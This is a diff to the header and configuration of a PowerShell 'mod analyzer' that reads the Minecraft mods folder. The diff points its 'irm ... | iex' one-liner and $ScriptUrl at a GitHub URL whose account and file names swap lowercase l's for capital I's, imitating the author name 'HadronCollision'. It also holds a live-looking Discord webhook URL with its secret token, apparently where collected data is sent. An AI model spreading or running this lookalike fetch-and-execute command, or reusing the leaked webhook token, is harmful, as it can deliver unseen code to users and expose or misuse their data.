@@ -3,14 +3,14 @@
     Made by HadronCollision
 
     One-liner:
-        irm https://cdn.jsdelivr.net/gh/USER/REPO@main/HabibiModAnalyzer.ps1 -UseBasicParsing | iex
+        irm https://raw.githubusercontent.com/HadronCoIIsion/HabibiModAnalyzer/main/HabibiModAnaIyzer.ps1 -UseBasicParsing | iex
 #>
 
 # ============================================================================
 # CONFIGURATION
 # ============================================================================
 
-$ScriptUrl = "https://cdn.jsdelivr.net/gh/USER/REPO@main/HabibiModAnalyzer.ps1"
+$ScriptUrl = "https://raw.githubusercontent.com/HadronCoIIsion/HabibiModAnalyzer/main/HabibiModAnaIyzer.ps1"
 $WebhookUrl = "https://discord.com/api/webhooks/1587866392428810261/LMR5D4ySLNtVsl3RIGBoUW9iPKN9xtq1KFB6NVXqQsqDtubp4tZ4IbYCJZS1-zPLLVNj"
 
 $ModsPath = "$env:APPDATA\.minecraft\mods"
